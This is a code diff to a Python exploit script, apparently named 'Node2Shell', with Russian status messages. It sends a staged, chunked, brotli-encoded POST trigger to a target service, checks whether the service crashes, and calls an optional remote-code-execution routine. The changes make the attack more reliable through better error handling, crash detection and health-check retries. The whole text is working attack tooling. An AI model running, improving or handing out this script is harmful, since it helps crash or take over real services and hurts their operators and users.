@@ -170,30 +170,36 @@ def healthy(host, port, timeout=2.0) -> bool:
         ok = resp.status == 200 and b'"ok"' in resp.read()
         conn.close()
         return ok
-    except OSError:
+    except (OSError, http.client.HTTPException):
         return False
 
 
-def send_trigger(host, port, path, timeout=20.0) -> bytes:
+def send_trigger(host, port, path, timeout=20.0):
     first, second = trigger_stages()
     print(f"[*] payload: {len(first)} bytes + {len(second)} bytes (sha256 {TRIGGER_SHA256[:16]}...)")
-    sock = socket.create_connection((host, port), timeout=timeout)
     try:
-        sock.sendall(
-            f"POST {path} HTTP/1.1\r\nHost: target\r\n"
-            f"User-Agent: {user_agent()}\r\n"
-            "Content-Type: application/json\r\n"
-            "Content-Encoding: br\r\n"
-            "Transfer-Encoding: chunked\r\n"
-            "Connection: close\r\n\r\n".encode()
-        )
-        sock.sendall(chunk(first))
-        time.sleep(0.5)
+        sock = socket.create_connection((host, port), timeout=timeout)
+    except OSError as error:
+        print(f"[!] не удалось подключиться: {error}")
+        return b"", True
+    died = False
+    try:
         try:
+            sock.sendall(
+                f"POST {path} HTTP/1.1\r\nHost: target\r\n"
+                f"User-Agent: {user_agent()}\r\n"
+                "Content-Type: application/json\r\n"
+                "Content-Encoding: br\r\n"
+                "Transfer-Encoding: chunked\r\n"
+                "Connection: close\r\n\r\n".encode()
+            )
+            sock.sendall(chunk(first))
+            time.sleep(0.5)
             sock.sendall(chunk(second) + b"0\r\n\r\n")
         except OSError:
-            return b""
+            return b"", True
         data = b""
+        timed_out = False
         try:
             sock.settimeout(3.0)
             while len(data) < 512:
@@ -201,9 +207,13 @@ def send_trigger(host, port, path, timeout=20.0) -> bytes:
                 if not part:
                     break
                 data += part
+        except socket.timeout:
+            timed_out = True
         except OSError:
-            pass
-        return data
+            died = True
+        if not data and not timed_out:
+            died = True
+        return data, died
     finally:
         sock.close()
 
@@ -245,17 +255,30 @@ def main() -> int:
 
     before = healthy(args.host, args.port)
     print(f"[*] service healthy before: {before}")
+    if not before:
+        for _ in range(20):
+            time.sleep(0.5)
+            if healthy(args.host, args.port):
+                before = True
+                break
+        if not before:
+            print("[!] сервис уже недоступен — триггер отправлять некуда", flush=True)
+            return 2
+        print("[*] сервис успел восстановиться, продолжаю")
 
     if args.rce:
         attempt_rce(args.host, args.port, args.poc_dir)
 
     print(f"[*] sending Node2Shell trigger to http://{args.host}:{args.port}{args.path}")
-    response = send_trigger(args.host, args.port, args.path)
+    response, died = send_trigger(args.host, args.port, args.path)
     print(f"    response bytes: {response[:80]!r}")
+    if died:
+        print("[*] соединение оборвано сразу после payload — похоже на падение процесса")
 
     print("[*] waiting for the crash to take the service down...")
     down = False
-    for _ in range(20):
+    attempts = 60 if died else 40
+    for _ in range(attempts):
         if not healthy(args.host, args.port):
             down = True
             break
